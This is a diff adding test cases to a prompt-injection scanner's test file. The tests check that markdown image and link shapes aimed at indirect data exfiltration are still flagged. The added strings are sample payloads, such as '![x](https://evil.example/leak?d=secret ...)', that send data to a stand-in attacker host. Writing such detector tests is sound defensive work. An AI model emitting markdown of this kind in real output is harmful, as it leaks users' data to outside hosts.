@@ -446,4 +446,18 @@ describe('markdown rules — pathological inputs stay near-linear (issue #1348)'
     expect(rules.filter((r) => r === 'IndirectExfil.MarkdownImage')).toHaveLength(1);
     expect(rules.filter((r) => r === 'IndirectExfil.MarkdownLink')).toHaveLength(4);
   });
+
+  // Review on #1379 — an earlier bound rejected whitespace/`(` in the URL
+  // tail and newlines/>512 chars in the label, so these ordinary markdown
+  // shapes bypassed detection. They must stay flagged.
+  it.each<[string, string, string]>([
+    ['image with a quoted title', '![x](https://evil.example/leak?d=secret "logo")', 'IndirectExfil.MarkdownImage'],
+    ['link with a quoted title', '[doc](https://evil.example/click?next=1 "t")', 'IndirectExfil.MarkdownLink'],
+    ['image URL containing parentheses', '![x](https://evil.example/leak?d=a(b))', 'IndirectExfil.MarkdownImage'],
+    ['image with a two-line alt', '![first line\nsecond line](https://evil.example/leak?d=s)', 'IndirectExfil.MarkdownImage'],
+    ['image with a 600-char alt', `![${'a'.repeat(600)}](https://evil.example/leak?d=s)`, 'IndirectExfil.MarkdownImage'],
+  ])('flags %s after hardening', (_label, content, rule) => {
+    const rules = scanForInjectionSignals(content).map((s) => s.rule);
+    expect(rules).toContain(rule);
+  });
 });
